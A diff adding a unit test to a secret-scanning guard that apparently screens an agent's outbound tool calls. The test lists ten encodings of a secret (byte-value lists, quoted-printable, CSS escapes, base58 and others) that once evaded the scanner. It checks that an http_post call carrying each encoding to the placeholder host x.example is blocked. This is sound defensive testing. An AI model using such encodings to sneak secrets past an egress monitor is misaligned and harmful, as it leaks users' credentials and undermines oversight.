@@ -723,6 +723,64 @@ class TestEncodedSecrets(GuardCase):
         ):
             self.assertEqual(scan_secrets(payload), [])
 
+    def test_scan_secrets_byte_list_and_mail_encodings(self):
+        # Forms reproduced as allowed before v0.21.26: quoted-
+        # printable, decimal/octal/binary/0x byte-value lists, CSS
+        # escapes, and base58 all slipped past the shape scan.
+        raw = SECRET.encode()
+
+        def base58(data):
+            alphabet = ("123456789ABCDEFGHJKLMNPQRSTUVWXYZ"
+                        "abcdefghijkmnopqrstuvwxyz")
+            number = int.from_bytes(data, "big")
+            out = ""
+            while number:
+                number, rem = divmod(number, 58)
+                out = alphabet[rem] + out
+            return out
+
+        forms = {
+            "quoted_printable": "".join(f"={b:02X}" for b in raw),
+            "decimal_comma": ",".join(str(b) for b in raw),
+            "decimal_space": " ".join(str(b) for b in raw),
+            "char_code": "String.fromCharCode("
+                         + ",".join(str(b) for b in raw) + ")",
+            "json_bytes": "[" + ", ".join(str(b) for b in raw) + "]",
+            "octal_space": " ".join(f"{b:o}" for b in raw),
+            "binary_space": " ".join(f"{b:08b}" for b in raw),
+            "hex_0x_list": ",".join(f"0x{b:02x}" for b in raw),
+            "css_escape": "".join(f"\\{b:x} " for b in raw),
+            "base58": base58(raw),
+        }
+        for name, payload in forms.items():
+            with self.subTest(encoding=name):
+                self.assertTrue(scan_secrets(payload))
+                with self.assertRaises(Blocked):
+                    self.guard.call("http_post",
+                                    url="https://x.example", body=payload)
+        self.assertEqual(self.guard.egress_log, [])
+        # Known values with no shape are caught in these forms too,
+        # and ordinary number lists, mail text, CSS quotes, and a
+        # benign base58 token stay allowed.
+        password = "correcthorsebatterystaple99"
+        for payload in (
+            ",".join(str(b) for b in password.encode()),
+            " ".join(f"{b:08b}" for b in password.encode()),
+            "".join(f"={b:02X}" for b in password.encode()),
+            base58(password.encode()),
+        ):
+            self.assertTrue(scan_secrets(payload, (password,)))
+        for payload in (
+            "order 104,116,116,112 shipped",
+            "rgb(255, 128, 0) color",
+            "meeting 10, 20, 30, 40, 50, 60, 70, 80 minutes",
+            "1, 2, 3, 4, 5, 6, 7, 8, 9, 10 counting",
+            "caf=C3=A9 menu du jour",
+            'content: "\\201C hello \\201D"',
+            base58(b"hello world this is a test"),
+        ):
+            self.assertEqual(scan_secrets(payload), [])
+
     def test_benign_encoded_payloads_not_blocked(self):
         benign = [
             base64.b64encode(b"build is green and all tests passed").decode(),
